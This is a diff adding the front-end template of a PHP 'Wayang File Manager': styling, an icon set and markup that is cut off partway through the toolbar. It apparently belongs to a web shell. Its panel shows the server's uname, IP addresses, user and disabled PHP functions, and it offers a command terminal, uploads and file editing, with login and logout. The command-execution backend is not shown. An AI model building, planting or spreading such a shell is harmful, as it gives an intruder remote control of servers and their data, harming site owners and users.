+  --line:#222a3a; --line2:#2b3547;
+  --gold:#c9a227; --gold2:#e8c552;
+  --ink:#e8eaf0; --muted:#8b93a7; --dim:#6b7280;
+  --red:#e05555; --green:#4cc38a; --accent:#7b4bd8;
+  --radius:14px; --shadow:0 10px 30px rgba(0,0,0,.35);
+}
+*{box-sizing:border-box;}
+html,body{margin:0;}
+body{
+  font-family:-apple-system,"Segoe UI",system-ui,Roboto,"Helvetica Neue",Arial,sans-serif;
+  color:var(--ink); background:var(--bg); min-height:100vh;
+  background-image:
+    linear-gradient(180deg, rgba(11,14,20,.70) 0%, rgba(11,14,20,.84) 100%),
+    url('https://i.ibb.co.com/yn1jvVCZ/images.jpg');
+  background-size:cover;
+  background-position:center center;
+  background-repeat:no-repeat;
+  background-attachment:fixed;
+  -webkit-font-smoothing:antialiased;
+}
+a{color:inherit;text-decoration:none;}
+.i{width:18px;height:18px;flex:none;display:inline-block;vertical-align:-3px;}
+svg.i{stroke:currentColor;fill:none;stroke-width:1.8;stroke-linecap:round;stroke-linejoin:round;}
+
+.c-folder{color:var(--gold2);}
+.c-code{color:#5b9dff;}
+.c-image{color:#c78bff;}
+.c-archive{color:#ffb45e;}
+.c-doc{color:#ff7d73;}
+.c-sheet{color:#5fd68c;}
+.c-audio{color:#4fd6d2;}
+.c-video{color:#ff7ab8;}
+.c-data{color:#6fe3c0;}
+.c-file{color:#98a2b3;}
+
+.app{display:flex;max-width:1240px;margin:0 auto;min-height:100vh;}
+
+.sidebar{
+  width:250px;flex:none;background:var(--bg2);border-right:1px solid var(--line);
+  padding:18px 12px;position:sticky;top:0;height:100vh;overflow-y:auto;
+  display:flex;flex-direction:column;gap:14px;
+}
+.brand{display:flex;align-items:center;gap:10px;padding:2px 6px;}
+.brand-aksara{font-family:"Javanese Text","Noto Sans Javanese","Segoe UI Historic",serif;color:var(--gold2);text-shadow:0 0 14px rgba(201,162,39,.35);font-size:24px;line-height:1.15;flex:none;}
+.brand-name{font-weight:700;letter-spacing:.3px;color:var(--gold2);font-size:15px;line-height:1.1;}
+.brand-name small{display:block;font-weight:500;color:var(--muted);font-size:10px;letter-spacing:.6px;text-transform:uppercase;}
+.side-title{font-size:11px;text-transform:uppercase;letter-spacing:1px;color:var(--dim);padding:0 8px;margin:2px 0;}
+.tree{list-style:none;margin:0;padding:0;}
+.tree ul{list-style:none;margin:0;padding:0 0 0 16px;}
+.tree details>summary{list-style:none;cursor:pointer;}
+.tree details>summary::-webkit-details-marker{display:none;}
+.tree-root{
+  display:flex;align-items:center;gap:8px;padding:7px 10px;border-radius:9px;
+  color:var(--ink);font-size:13.5px;font-weight:600;margin-bottom:4px;
+}
+.tree-root:hover{background:var(--panel2);}
+.tree-root .i{color:var(--gold2);}
+.tree-node{
+  display:flex;align-items:center;gap:7px;padding:6px 10px 6px 4px;border-radius:9px;
+  font-size:13px;color:var(--ink);white-space:nowrap;
+}
+.tree-node:hover{background:var(--panel2);}
+.tree-node.current{background:rgba(201,162,39,.12);color:var(--gold2);}
+.tree-node.current .c-folder{color:var(--gold2);}
+.tree-node a{flex:1;overflow:hidden;text-overflow:ellipsis;min-width:0;}
+.tree-node .tw{width:14px;flex:none;color:var(--dim);display:flex;align-items:center;justify-content:center;}
+.tree-node .tw .i{width:12px;height:12px;transition:transform .15s;}
+details[open] > summary .tw .i{transform:rotate(90deg);}
+.side-foot{margin-top:auto;font-size:11px;color:var(--dim);padding:8px 10px;border-top:1px solid var(--line);}
+.stats{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:10px 12px;}
+.stat{display:flex;justify-content:space-between;align-items:center;font-size:12.5px;color:var(--muted);padding:3px 0;}
+.stat span{display:inline-flex;align-items:center;gap:6px;}
+.stat b{color:var(--ink);font-weight:600;font-size:12.5px;}
+.stat .i{width:14px;height:14px;color:var(--gold);}
+.tree-empty{font-size:12px;color:var(--dim);padding:2px 10px 6px;}
+
+.content{flex:1;min-width:0;padding:22px 26px 14px;display:flex;flex-direction:column;gap:14px;}
+.topbar{display:flex;align-items:flex-start;justify-content:space-between;gap:12px;flex-wrap:wrap;}
+h1{margin:0;font-size:22px;color:var(--gold2);letter-spacing:.3px;display:flex;align-items:center;gap:12px;}
+h1 .brand-aksara{font-size:30px;}
+.c-gold{color:var(--gold2);}
+h1 .tw{color:var(--ink);font-weight:400;}
+.quote{margin:7px 0 0;color:var(--muted);font-style:italic;font-size:13px;border-left:3px solid var(--accent);padding-left:10px;max-width:580px;}
+
+.sysinfo{
+  display:grid;grid-template-columns:repeat(auto-fit,minmax(210px,1fr));gap:8px 18px;
+  background:
+    linear-gradient(180deg, rgba(11,14,20,.88), rgba(11,14,20,.93)),
+    url('https://i.ibb.co.com/yn1jvVCZ/images.jpg') center/cover no-repeat,
+    #0b0e14;
+  border:1px solid rgba(201,162,39,.35);border-radius:12px;
+  padding:14px 16px;font-size:12.5px;
+  box-shadow:0 6px 24px rgba(0,0,0,.35), inset 0 0 0 1px rgba(232,197,82,.06);
+}
+.sysinfo .kv{display:flex;align-items:baseline;gap:8px;min-width:0;}
+.sysinfo .kv .k{
+  color:var(--dim);text-transform:uppercase;letter-spacing:.8px;font-size:10.5px;flex:none;
+  width:92px;text-align:right;
+}
+.sysinfo .kv .v{color:var(--ink);font-weight:500;word-break:break-all;min-width:0;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;}
+.sysinfo .kv .v.gold{color:var(--gold2);}
+.sysinfo .kv.wide{grid-column:1/-1;}
+.sysinfo .kv.wide .k{width:92px;}
+.sysinfo .kv.wide .v{white-space:normal;line-height:1.45;}
+
+.crumb{display:flex;align-items:center;gap:4px;flex-wrap:wrap;background:var(--panel);border:1px solid var(--line);border-radius:11px;padding:8px 12px;font-size:13.5px;}
+.crumb a{color:var(--gold);font-weight:500;display:inline-flex;align-items:center;gap:5px;padding:3px 6px;border-radius:6px;}
+.crumb a:hover{color:var(--gold2);background:var(--panel2);}
+.crumb a.here{color:var(--ink);}
+.crumb .sep{color:var(--dim);}
+
+.msg{padding:11px 14px;border-radius:11px;font-size:13.5px;border:1px solid var(--line);display:flex;align-items:center;gap:9px;}
+.msg.ok{background:rgba(76,195,138,.12);border-color:rgba(76,195,138,.35);color:#a7e8c5;}
+.msg.err{background:rgba(224,85,85,.12);border-color:rgba(224,85,85,.4);color:#f3b6b6;}
+
+.toolbar{display:flex;align-items:center;justify-content:space-between;gap:10px;flex-wrap:wrap;}
+.toolbar .btn{min-height:36px;}
+.toolgroup{display:flex;gap:8px;align-items:center;flex-wrap:wrap;}
+
+.btn{
+  display:inline-flex;align-items:center;gap:7px;cursor:pointer;
+  border:1px solid var(--line2);border-radius:10px;background:var(--panel2);
+  color:var(--ink);padding:8px 13px;font-size:13px;font-family:inherit;font-weight:500;
+  transition:all .15s;
+}
+.btn:hover{border-color:var(--gold);color:var(--gold2);transform:translateY(-1px);}
+.btn.gold{background:linear-gradient(180deg,rgba(201,162,39,.18),rgba(201,162,39,.06));border-color:rgba(201,162,39,.5);color:var(--gold2);}
+.btn.red{border-color:rgba(224,85,85,.45);color:#f3b0b0;}
+.btn.red:hover{border-color:var(--red);}
+.btn.icon{padding:8px;width:36px;height:36px;justify-content:center;}
+.btn.on{border-color:var(--gold);color:var(--gold2);background:rgba(201,162,39,.14);}
+.btn.sm{padding:5px 8px;border-radius:8px;border-color:transparent;background:transparent;color:var(--muted);}
+.btn.sm:hover{background:var(--panel2);color:var(--gold2);border-color:var(--line2);}
+.btn.sm .i{width:15px;height:15px;}
+.btn.sm.red:hover{color:var(--red);}
+
+.toolform{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:12px 14px;animation:fadein .18s ease;}
+.toolform form{display:flex;gap:8px;flex-wrap:wrap;align-items:center;}
+.toolform label{font-size:12.5px;color:var(--muted);}
+@keyframes fadein{from{opacity:0;transform:translateY(-4px);}to{opacity:1;transform:none;}}
+
+input[type=text],textarea{
+  background:var(--bg);color:var(--ink);border:1px solid var(--line2);border-radius:9px;
+  padding:8px 11px;font-size:13.5px;font-family:inherit;
+}
+input[type=text]:focus,textarea:focus{outline:none;border-color:var(--gold);}
+input[type=text]{min-width:200px;}
+input[type=file]{color:var(--muted);font-size:12.5px;width:auto;}
+.search-wrap{position:relative;}
+.search-wrap .i{position:absolute;left:9px;top:50%;transform:translateY(-50%);color:var(--dim);width:16px;height:16px;vertical-align:0;}
+input[type=text].search{min-width:190px;padding:8px 11px 8px 34px;}
+.search:focus{outline:none;border-color:var(--gold);}
+
+.term{background:#07090d;border:1px solid var(--line);border-radius:12px;overflow:hidden;}
+.term-head{display:flex;align-items:center;gap:10px;padding:7px 12px;background:var(--panel);border-bottom:1px solid var(--line);font-size:12px;}
+.term-title{color:var(--gold2);font-weight:600;display:inline-flex;align-items:center;gap:6px;flex:none;}
+.term-cwd{color:var(--dim);font-family:ui-monospace,Consolas,monospace;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;flex:1;min-width:0;}
+.term-head .grow{flex:none;}
+.term-body{max-height:340px;min-height:120px;overflow-y:auto;padding:12px 14px;font-family:ui-monospace,"Cascadia Code","SF Mono",Consolas,monospace;font-size:12.5px;line-height:1.5;background:#07090d;}
+.term-body pre{margin:0;white-space:pre-wrap;word-break:break-all;color:#d6e2f0;}
+.term-body pre.cmdline{color:var(--gold2);margin-top:8px;}
+.term-body pre.cmdline:first-child{margin-top:0;}
+.term-body pre.err{color:#f3b6b6;}
+.term-input{display:flex;gap:8px;align-items:center;padding:8px 12px;border-top:1px solid var(--line);background:var(--panel);}
+.term-prompt{color:var(--gold2);font-family:ui-monospace,Consolas,monospace;font-weight:600;flex:none;font-size:12.5px;}
+input#termcmd{min-width:0;flex:1;background:#07090d;border:1px solid var(--line2);color:var(--ink);border-radius:8px;padding:7px 10px;font-family:ui-monospace,Consolas,monospace;font-size:12.5px;}
+input#termcmd:focus{outline:none;border-color:var(--gold);}
+
+.listhead{display:grid;background:var(--bg2);grid-template-columns:34px minmax(0,1fr) 92px 140px 176px;gap:10px;align-items:center;padding:8px 14px;font-size:11px;text-transform:uppercase;letter-spacing:1px;color:var(--dim);border-bottom:1px solid var(--line);}
+.listhead .right{text-align:right;}
+
+.filelist{background:var(--panel);border:1px solid var(--line);border-radius:var(--radius);overflow:hidden;}
+.filelist.list .fitem{display:grid;grid-template-columns:34px minmax(0,1fr) 92px 140px 176px;gap:10px;align-items:center;padding:9px 14px;border-bottom:1px solid var(--line);}
+.filelist.list .fitem:last-child{border-bottom:none;}
+.fitem{transition:background .12s;}
+.filelist.list .fitem:hover{background:rgba(201,162,39,.05);}
+.fico{display:flex;align-items:center;color:var(--muted);}
+.fico .i{width:20px;height:20px;}
+.fname{min-width:0;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;font-size:14px;}
+.fname a:hover{color:var(--gold2);text-decoration:underline;}
+.fname.dim{color:var(--muted);}
+.fsize,.ftime{color:var(--muted);font-size:12.5px;white-space:nowrap;}
+.fsize{text-align:right;}
+.fitem-parent .fname a{color:var(--muted);font-weight:500;}
+.fitem-parent .fname a:hover{color:var(--gold2);}
+.filelist.list .fitem.dir{cursor:pointer;}
+.filelist.list .fitem.dir:hover{background:rgba(201,162,39,.07);}
+.filelist.grid .fitem.dir{cursor:pointer;}
+.fitem.dir .fname a{color:var(--gold2);font-weight:500;}
+.facts{display:flex;gap:4px;justify-content:flex-end;align-items:center;}
+.empty{padding:30px;text-align:center;color:var(--dim);font-size:14px;}
+.empty .i{display:block;margin:0 auto 10px;width:40px;height:40px;color:var(--dim);}
+
+.filelist.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(150px,1fr));gap:12px;padding:16px;background:transparent;border:none;overflow:visible;}
+.filelist.grid .fitem{
+  display:flex;flex-direction:column;align-items:center;gap:7px;text-align:center;
+  padding:22px 12px 16px;background:var(--panel);border:1px solid var(--line);border-radius:13px;
+  transition:all .15s;position:relative;min-height:120px;
+}
+.filelist.grid .fitem:hover{border-color:var(--gold);transform:translateY(-2px);box-shadow:var(--shadow);}
+.filelist.grid .fico .i{width:40px;height:40px;}
+.filelist.grid .fname{max-width:100%;font-size:13.5px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;}
+.filelist.grid .fsize{font-size:11.5px;color:var(--dim);}
+.filelist.grid .ftime{display:none;}
+.filelist.grid .facts{position:absolute;top:8px;right:8px;opacity:0;transition:opacity .15s;background:var(--bg2);border:1px solid var(--line);border-radius:8px;padding:2px;}
+.filelist.grid .fitem:hover .facts{opacity:1;}
+@media (hover:none){ .filelist.grid .facts{opacity:1;} }
+
+body.view-grid .listhead{display:none;}
+
+.editor{background:var(--panel);border:1px solid var(--line);border-radius:var(--radius);padding:16px;}
+.editor h3{margin:0 0 12px;font-size:14px;color:var(--gold);display:flex;align-items:center;gap:8px;}
+.editor textarea{width:100%;min-height:420px;background:var(--bg);color:var(--ink);border:1px solid var(--line2);border-radius:10px;padding:14px;font-family:ui-monospace,"Cascadia Code","SF Mono",Consolas,monospace;font-size:13px;line-height:1.55;resize:vertical;}
+.editor textarea:focus{outline:none;border-color:var(--gold);}
+.editor .row{display:flex;gap:8px;margin-top:10px;flex-wrap:wrap;}
+
+footer{margin-top:auto;text-align:center;color:var(--dim);font-size:11.5px;padding:8px 0 2px;}
+footer b{color:var(--gold);}
+
+@media(max-width:860px){
+  .app{flex-direction:column;}
+  .sidebar{width:100%;height:auto;max-height:42vh;position:static;border-right:none;border-bottom:1px solid var(--line);}
+  .content{padding:16px 14px;}
+  .fsize,.ftime{display:none;}
+  .listhead{grid-template-columns:34px minmax(0,1fr) auto;}
+  .filelist.list .fitem{grid-template-columns:34px minmax(0,1fr) auto;}
+  h1{font-size:19px;}
+}
+.wfm-overlay{position:fixed;inset:0;z-index:1000;background:rgba(5,7,11,.7);backdrop-filter:blur(3px);display:flex;align-items:center;justify-content:center;opacity:0;visibility:hidden;transition:opacity .18s ease,visibility .18s;}
+.wfm-overlay.show{opacity:1;visibility:visible;}
+.wfm-modal{width:min(92vw,420px);background:var(--panel);border:1px solid rgba(201,162,39,.5);border-radius:16px;padding:22px 20px 18px;box-shadow:0 24px 60px rgba(0,0,0,.6),inset 0 0 0 1px rgba(232,197,82,.06);transform:translateY(12px) scale(.97);transition:transform .18s ease;}
+.wfm-overlay.show .wfm-modal{transform:none;}
+.mm-title{font-weight:700;color:var(--gold2);font-size:16px;display:flex;align-items:center;gap:9px;margin-bottom:9px;}
+.mm-title .i{width:18px;height:18px;color:var(--gold);}
+.mm-msg{color:var(--muted);font-size:13.5px;line-height:1.55;margin:0 0 16px;word-break:break-word;}
+.mm-input{width:100%;background:var(--bg);color:var(--ink);border:1px solid var(--line2);border-radius:9px;padding:10px 12px;font-size:14px;font-family:inherit;margin-bottom:16px;outline:none;}
+.mm-input:focus{border-color:var(--gold);box-shadow:0 0 0 3px rgba(201,162,39,.15);}
+.mm-actions{display:flex;justify-content:flex-end;gap:9px;}
+</style>
+</head>
+<body>
+
+<svg width="0" height="0" style="position:absolute" aria-hidden="true">
+  <defs>
+    <symbol id="i-folder" viewBox="0 0 24 24">
+      <path d="M3 7a2 2 0 0 1 2-2h4l2 2h8a2 2 0 0 1 2 2v8a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V7z" fill="currentColor" opacity="0.18"/>
+      <path d="M3 7a2 2 0 0 1 2-2h4l2 2h8a2 2 0 0 1 2 2v8a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V7z"/>
+    </symbol>
+    <symbol id="i-home" viewBox="0 0 24 24">
+      <path d="M3 10.5 12 3l9 7.5"/>
+      <path d="M5 10v9a1.5 1.5 0 0 0 1.5 1.5h11A1.5 1.5 0 0 0 19 19v-9"/>
+      <path d="M9.5 20.5v-6h5v6"/>
+    </symbol>
+    <symbol id="i-up" viewBox="0 0 24 24">
+      <line x1="12" y1="19" x2="12" y2="5"/>
+      <polyline points="5 12 12 5 19 12"/>
+    </symbol>
+    <symbol id="i-file" viewBox="0 0 24 24">
+      <path d="M13.5 3H7a2 2 0 0 0-2 2v14a2 2 0 0 0 2 2h10a2 2 0 0 0 2-2V9.5L13.5 3z"/>
+      <path d="M13.5 3v6.5H20"/>
+    </symbol>
+    <symbol id="i-code" viewBox="0 0 24 24">
+      <polyline points="15.5 18 21.5 12 15.5 6"/>
+      <polyline points="8.5 6 2.5 12 8.5 18"/>
+    </symbol>
+    <symbol id="i-image" viewBox="0 0 24 24">
+      <rect x="3" y="4" width="18" height="16" rx="2"/>
+      <circle cx="8.5" cy="9.5" r="1.5"/>
+      <polyline points="21 15.5 16 10.5 5 20"/>
+    </symbol>
+    <symbol id="i-archive" viewBox="0 0 24 24">
+      <path d="M21 8.5 12 3 3 8.5v7L12 21l9-5.5v-7z"/>
+      <polyline points="3.3 8.7 12 13.5 20.7 8.7"/>
+      <line x1="12" y1="21" x2="12" y2="13.5"/>
+    </symbol>
+    <symbol id="i-file-text" viewBox="0 0 24 24">
+      <path d="M13.5 3H7a2 2 0 0 0-2 2v14a2 2 0 0 0 2 2h10a2 2 0 0 0 2-2V9.5L13.5 3z"/>
+      <path d="M13.5 3v6.5H20"/>
+      <line x1="9" y1="13" x2="15" y2="13"/>
+      <line x1="9" y1="17" x2="15" y2="17"/>
+    </symbol>
+    <symbol id="i-sheet" viewBox="0 0 24 24">
+      <rect x="3" y="3" width="7" height="7" rx="1"/>
+      <rect x="14" y="3" width="7" height="7" rx="1"/>
+      <rect x="14" y="14" width="7" height="7" rx="1"/>
+      <rect x="3" y="14" width="7" height="7" rx="1"/>
+    </symbol>
+    <symbol id="i-audio" viewBox="0 0 24 24">
+      <path d="M9 18V5l12-2v13"/>
+      <circle cx="6" cy="18" r="3"/>
+      <circle cx="18" cy="16" r="3"/>
+    </symbol>
+    <symbol id="i-video" viewBox="0 0 24 24">
+      <rect x="3" y="4" width="18" height="16" rx="2"/>
+      <line x1="7" y1="4" x2="7" y2="20"/>
+      <line x1="17" y1="4" x2="17" y2="20"/>
+      <line x1="3" y1="9" x2="7" y2="9"/>
+      <line x1="3" y1="15" x2="7" y2="15"/>
+      <line x1="17" y1="9" x2="21" y2="9"/>
+      <line x1="17" y1="15" x2="21" y2="15"/>
+    </symbol>
+    <symbol id="i-data" viewBox="0 0 24 24">
+      <ellipse cx="12" cy="5" rx="8" ry="3"/>
+      <path d="M4 5v14c0 1.66 3.58 3 8 3s8-1.34 8-3V5"/>
+      <path d="M4 12c0 1.66 3.58 3 8 3s8-1.34 8-3"/>
+    </symbol>
+    <symbol id="i-download" viewBox="0 0 24 24">
+      <path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/>
+      <polyline points="7 10 12 15 17 10"/>
+      <line x1="12" y1="15" x2="12" y2="3"/>
+    </symbol>
+    <symbol id="i-edit" viewBox="0 0 24 24">
+      <path d="M12 20h9"/>
+      <path d="M16.5 3.5a2.121 2.121 0 0 1 3 3L7 19l-4 1 1-4L16.5 3.5z"/>
+    </symbol>
+    <symbol id="i-rename" viewBox="0 0 24 24">
+      <polyline points="4 7 4 4 20 4 20 7"/>
+      <line x1="9" y1="20" x2="15" y2="20"/>
+      <line x1="12" y1="4" x2="12" y2="20"/>
+    </symbol>
+    <symbol id="i-trash" viewBox="0 0 24 24">
+      <polyline points="3 6 5 6 21 6"/>
+      <path d="M19 6v14a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2V6m3 0V4a2 2 0 0 1 2-2h4a2 2 0 0 1 2 2v2"/>
+      <line x1="10" y1="11" x2="10" y2="17"/>
+      <line x1="14" y1="11" x2="14" y2="17"/>
+    </symbol>
+    <symbol id="i-upload" viewBox="0 0 24 24">
+      <path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/>
+      <polyline points="17 8 12 3 7 8"/>
+      <line x1="12" y1="3" x2="12" y2="15"/>
+    </symbol>
+    <symbol id="i-plus" viewBox="0 0 24 24">
+      <line x1="12" y1="5" x2="12" y2="19"/>
+      <line x1="5" y1="12" x2="19" y2="12"/>
+    </symbol>
+    <symbol id="i-folder-plus" viewBox="0 0 24 24">
+      <path d="M3 7a2 2 0 0 1 2-2h4l2 2h8a2 2 0 0 1 2 2v8a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V7z" fill="currentColor" opacity="0.18"/>
+      <path d="M3 7a2 2 0 0 1 2-2h4l2 2h8a2 2 0 0 1 2 2v8a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V7z"/>
+      <line x1="12" y1="10.5" x2="12" y2="16.5"/>
+      <line x1="9" y1="13.5" x2="15" y2="13.5"/>
+    </symbol>
+    <symbol id="i-file-plus" viewBox="0 0 24 24">
+      <path d="M13.5 3H7a2 2 0 0 0-2 2v14a2 2 0 0 0 2 2h10a2 2 0 0 0 2-2V9.5L13.5 3z"/>
+      <path d="M13.5 3v6.5H20"/>
+      <line x1="12" y1="11" x2="12" y2="17"/>
+      <line x1="9" y1="14" x2="15" y2="14"/>
+    </symbol>
+    <symbol id="i-refresh" viewBox="0 0 24 24">
+      <polyline points="23 4 23 10 17 10"/>
+      <path d="M20.49 15a9 9 0 1 1-2.12-9.36L23 10"/>
+    </symbol>
+    <symbol id="i-chevron" viewBox="0 0 24 24">
+      <polyline points="9 18 15 12 9 6"/>
+    </symbol>
+    <symbol id="i-search" viewBox="0 0 24 24">
+      <circle cx="11" cy="11" r="7"/>
+      <line x1="21" y1="21" x2="16.5" y2="16.5"/>
+    </symbol>
+    <symbol id="i-grid" viewBox="0 0 24 24">
+      <rect x="3" y="3" width="7" height="7" rx="1"/>
+      <rect x="14" y="3" width="7" height="7" rx="1"/>
+      <rect x="14" y="14" width="7" height="7" rx="1"/>
+      <rect x="3" y="14" width="7" height="7" rx="1"/>
+    </symbol>
+    <symbol id="i-list" viewBox="0 0 24 24">
+      <line x1="8" y1="6" x2="21" y2="6"/>
+      <line x1="8" y1="12" x2="21" y2="12"/>
+      <line x1="8" y1="18" x2="21" y2="18"/>
+      <line x1="3" y1="6" x2="3.01" y2="6"/>
+      <line x1="3" y1="12" x2="3.01" y2="12"/>
+      <line x1="3" y1="18" x2="3.01" y2="18"/>
+    </symbol>
+    <symbol id="i-x" viewBox="0 0 24 24">
+      <line x1="18" y1="6" x2="6" y2="18"/>
+      <line x1="6" y1="6" x2="18" y2="18"/>
+    </symbol>
+    <symbol id="i-check" viewBox="0 0 24 24">
+      <polyline points="20 6 9 17 4 12"/>
+    </symbol>
+    <symbol id="i-term" viewBox="0 0 24 24">
+      <rect x="3" y="4" width="18" height="16" rx="2"/>
+      <polyline points="7 9 10 12 7 15"/>
+      <line x1="12" y1="15" x2="17" y2="15"/>
+    </symbol>
+    <symbol id="i-logout" viewBox="0 0 24 24">
+      <path d="M9 21H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h4"/>
+      <polyline points="16 17 21 12 16 7"/>
+      <line x1="21" y1="12" x2="9" y2="12"/>
+    </symbol>
+    <symbol id="i-alert" viewBox="0 0 24 24">
+      <path d="M10.29 3.86 1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"/>
+      <line x1="12" y1="9" x2="12" y2="13"/>
+      <line x1="12" y1="17" x2="12.01" y2="17"/>
+    </symbol>
+    <symbol id="i-unzip" viewBox="0 0 24 24">
+      <polyline points="21 8 21 21 3 21 3 8"/>
+      <rect x="1" y="3" width="22" height="5"/>
+      <line x1="10" y1="12" x2="14" y2="12"/>
+      <line x1="12" y1="12" x2="12" y2="17"/>
+      <polyline points="10 15 12 17 14 15"/>
+    </symbol>
+  </defs>
+</svg>
+
+<div class="app">
+
+  <aside class="sidebar">
+    <div class="brand">
+      <span class="brand-aksara" title="Wayang">ꧮꧪꦁ</span>
+      <div class="brand-name">Wayang FM<small>File Manager</small></div>
+    </div>
+
+    <div class="side-title">Directory<?php echo ($current !== $root) ? ' · ' . htmlspecialchars(basename($current) === '' ? $current : basename($current)) : ''; ?></div>
+    <a class="tree-root" href="<?php echo dir_param('', $root, $root); ?>"><?php echo ico('i-home', '', 17); ?> Home (Root)</a>
+    <?php if (!empty($tree['children'])) { ?>
+    <ul class="tree"><?php render_tree($tree, '', $rel); ?></ul>
+    <?php } else { ?>
+    <div class="tree-empty">No subfolders here.</div>
+    <?php } ?>
+
+    <div class="side-title">Statistics</div>
+    <div class="stats">
+      <div class="stat"><span><?php echo ico('i-folder', '', 14); ?>Folders</span><b><?php echo (int)$nDirs; ?></b></div>
+      <div class="stat"><span><?php echo ico('i-file', '', 14); ?>Files</span><b><?php echo (int)$nFiles; ?></b></div>
+      <div class="stat"><span><?php echo ico('i-data', '', 14); ?>Size</span><b><?php echo human_size($totalBytes); ?></b></div>
+    </div>
+
+    <div class="side-foot">PHP <?php echo phpversion(); ?> · don't forget to rest</div>
+  </aside>
+
+  <main class="content">
+
+    <div class="topbar">
+      <div>
+        <h1>
+          <span class="brand-aksara">ꧮꧪꦁ</span>
+          <span class="tw">Wayang File Manager</span>
+        </h1>
+        <p class="quote">&ldquo;<?php echo htmlspecialchars($quote); ?>&rdquo;</p>
+      </div>
+      <div style="display:flex;gap:8px;align-items:center;">
+        <a class="btn" href="<?php echo htmlspecialchars($currentUrl); ?>"><?php echo ico('i-refresh', '', 16); ?> Refresh</a>
+        <form method="post" action="<?php echo htmlspecialchars($currentUrl); ?>"><button class="btn red" type="submit" name="wfm_logout" value="1" title="Logout"><?php echo ico('i-logout', '', 16); ?> Logout</button></form>
+      </div>
+    </div>
+
+    <div class="sysinfo">
+      <div class="kv"><span class="k">uname</span><span class="v gold"><?php echo htmlspecialchars($unameStr); ?></span></div>
+      <div class="kv"><span class="k">os type</span><span class="v"><?php echo htmlspecialchars($osType); ?></span></div>
+      <div class="kv"><span class="k">ip</span><span class="v gold"><?php echo htmlspecialchars($myIP); ?></span></div>
+      <div class="kv"><span class="k">server ip</span><span class="v gold"><?php echo htmlspecialchars($serverIP); ?></span></div>
+      <div class="kv"><span class="k">server</span><span class="v"><?php echo htmlspecialchars($srvSoft . ' · PHP ' . phpversion()); ?></span></div>
+      <div class="kv"><span class="k">user</span><span class="v"><?php echo htmlspecialchars(function_exists('get_current_user') ? @get_current_user() : '-'); ?></span></div>
+      <div class="kv wide"><span class="k">disabled</span><span class="v"><?php echo htmlspecialchars($disabledStr); ?></span></div>
+    </div>
+
+    <!-- BREADCRUMB NAVIGATION (clickable full path) -->
+    <div class="crumb" style="display:flex;align-items:center;gap:4px;flex-wrap:wrap;background:var(--panel);border:1px solid var(--line);border-radius:11px;padding:8px 12px;font-size:13px;font-family:ui-monospace,monospace;overflow-x:auto;">
+      <?php
+      // Get full path parts for breadcrumb
+      $fullPath = $current;
+      $pathParts = explode(DIRECTORY_SEPARATOR, str_replace('\\', '/', $fullPath));
+      $accumulated = '';
+      $first = true;
+      
+      echo '<a href="' . dir_param('', $root, $root) . '" style="color:var(--gold);font-weight:500;display:inline-flex;align-items:center;gap:5px;padding:3px 6px;border-radius:6px;">Home</a>';
+      
+      foreach ($pathParts as $part) {
+          if ($part === '') continue;
+          if ($first && strpos($part, ':') !== false) {
+              // Drive letter on Windows
+              $accumulated = $part;
+              $first = false;
+              echo '<span class="sep" style="color:var(--dim);">/</span>';
+              echo '<a href="' . dir_param('', $part, $root) . '" style="color:var(--gold);font-weight:500;display:inline-flex;align-items:center;gap:5px;padding:3px 6px;border-radius:6px;">' . htmlspecialchars($part) . '</a>';
+              continue;
+          }
+          if ($first) {
+              $accumulated = '/' . $part;
+              $first = false;
+          } else {
+              $accumulated .= '/' . $part;
+          }
+          echo '<span class="sep" style="color:var(--dim);">/</span>';
+          // Check if this is the last part (current directory)
+          if ($accumulated === str_replace('\\', '/', $current)) {
+              echo '<strong style="color:var(--ink);">' . htmlspecialchars($part) . '</strong>';
+          } else {
+              echo '<a href="' . dir_param('', $accumulated, $root) . '" style="color:var(--gold);font-weight:500;display:inline-flex;align-items:center;gap:5px;padding:3px 6px;border-radius:6px;">' . htmlspecialchars($part) . '</a>';
+          }
+      }
+      ?>
+    </div>
+
+    <?php if ($msg !== '') { ?>
+      <div class="msg <?php echo $msgType; ?>"><?php echo ico(($msgType === 'ok') ? 'i-check' : 'i-x', '', 16); ?><?php echo $msg; ?></div>
+    <?php } ?>
+
+    <?php if ($editFile !== null) { ?>
+      <!-- EDITOR (Plain save only) -->
+      <div class="editor">
+        <h3><?php echo ico('i-edit', 'c-gold', 18); ?> Editing: <?php echo htmlspecialchars($editFile); ?></h3>
+        <form method="post" action="<?php echo htmlspecialchars($currentUrl); ?>" id="editform">
+          <input type="hidden" name="action" value="save">
+          <input type="hidden" name="name" value="<?php echo htmlspecialchars($editFile); ?>">
+          <textarea name="content" id="editorcontent" spellcheck="false"><?php echo htmlspecialchars($editContent); ?></textarea>
+          <div class="row" style="flex-wrap:wrap; gap:8px; margin-top:10px;">
+            <button type="submit" class="btn gold">💾 Save</button>
+            <a class="btn" href="<?php echo htmlspecialchars($currentUrl); ?>">↩ Back</a>
+          </div>
+        </form>
+      </div>
+
+    <?php } else { ?>
+
+      <div class="toolbar">
+        <div class="toolgroup">
+          <button type="button" class="btn" id="t-term"><?php echo ico('i-term', '', 17); ?> Terminal</button>
+          <button type="button" class="btn gold" id="t-folder"><?php echo ico('i-folder-plus', '', 17); ?> New Folder</button>
+          <button type="button" class="btn" id="t-file"><?php echo ico('i-file-plus', '', 17); ?> New File</button>
+          <button type="button" class="btn" id="t-upload"><?php echo ico('i-upload', '', 17); ?> Upload</button>
+        </div>
+        <div class="toolgroup">
+          <div class="search-wrap">
+            <?php echo ico('i-search', '', 16); ?>
+            <input type="text" class="search" id="q" placeholder="Search files...">
+          </div>
